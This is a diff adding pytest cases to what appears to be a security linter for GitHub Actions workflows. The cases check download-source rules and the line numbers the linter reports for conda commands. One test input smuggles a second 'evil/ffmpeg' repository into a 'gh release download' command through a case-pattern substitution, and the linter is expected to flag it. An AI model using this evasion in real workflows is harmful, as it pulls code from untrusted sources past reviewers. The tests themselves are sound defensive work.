@@ -1098,3 +1098,33 @@ def test_conda_finding_names_the_line_of_the_command(tmp_path: Path) -> None:
 def test_conda_finding_names_the_line_of_the_run_command(tmp_path: Path) -> None:
     repo = _repo(tmp_path, {".github/workflows/w.yml": W + ">-\n          echo conda;\n          conda info --base\n"})
     assert [(f.rule, f.line) for f in _mod().run(repo)] == [("R5.6", 6)]
+
+
+@pytest.mark.parametrize(
+    ("text", "rules"),
+    [
+        (
+            W
+            + "gh release download v1 -R ubuntuokos/CFA--ffmpeg -p $(case x in x) echo a;; esac) -R evil/ffmpeg -p x\n",
+            ["R5.11"],
+        ),
+        (W + 'gh release download v1 -R ubuntuokos/CFA--ffmpeg -D $(echo ")") -p "cfa4-*"\n', []),
+    ],
+    ids=["case-pattern-inside-substitution", "quoted-paren-substitution-still-allowed"],
+)
+def test_case_pattern_substitution_is_unresolved(tmp_path: Path, text: str, rules: list[str]) -> None:
+    repo = _repo(tmp_path, {".github/workflows/w.yml": text})
+    assert _rules(repo) == rules
+
+
+@pytest.mark.parametrize(
+    ("text", "line"),
+    [
+        (W + ">-\n          echo ok &>/tmp/log mamba info;\n          conda info\n", 5),
+        (W + ">-\n          echo $(\n          mamba info)\n", 6),
+    ],
+    ids=["earliest-of-both-readings", "nested-command"],
+)
+def test_conda_line_is_the_earliest_command(tmp_path: Path, text: str, line: int) -> None:
+    repo = _repo(tmp_path, {".github/workflows/w.yml": text})
+    assert {f.line for f in _mod().run(repo) if f.rule == "R5.6"} == {line}
